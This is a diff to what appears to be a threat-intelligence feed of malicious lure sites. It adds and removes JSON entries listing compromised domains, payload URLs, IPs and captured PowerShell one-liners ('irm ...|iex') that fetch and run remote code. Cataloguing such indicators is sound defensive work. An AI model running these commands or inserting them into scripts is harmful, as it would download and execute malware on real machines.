@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "appraisalservicesaz.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/374a44f4f81119c8"
+    ],
+    "IP": [
+      "162.159.134.42"
+    ],
+    "Related": [],
+    "Payload": "irm 'codes-veri.beer/374a44f4f81119c8'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/374a44f4f81119c8"
+    ],
+    "ReportId": "cmx3pcats04hi0omlx7tbjnew",
+    "ScannedAt": "2026-11-30T20:09:49.806000+00:00"
+  },
+  {
     "UrlDomain": "nkbplaytech.com",
     "DeliveryUrl": [
       "casains.net",
@@ -5355,27 +5374,5 @@
     ],
     "ReportId": "cmwwl1v8y024o0omlfdmj1ia6",
     "ScannedAt": "2026-11-25T20:35:21.405000+00:00"
-  },
-  {
-    "UrlDomain": "financialprostore.com",
-    "DeliveryUrl": [
-      "browse-login.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "45.40.147.96"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-login.info/083af9e16202853f",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'browse-login[.]info/083af9e16202853f'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-login.info/083af9e16202853f"
-    ],
-    "ReportId": "cmwwkmver01io0omlprb0kkam",
-    "ScannedAt": "2026-11-25T20:23:41.768000+00:00"
   }
 ]
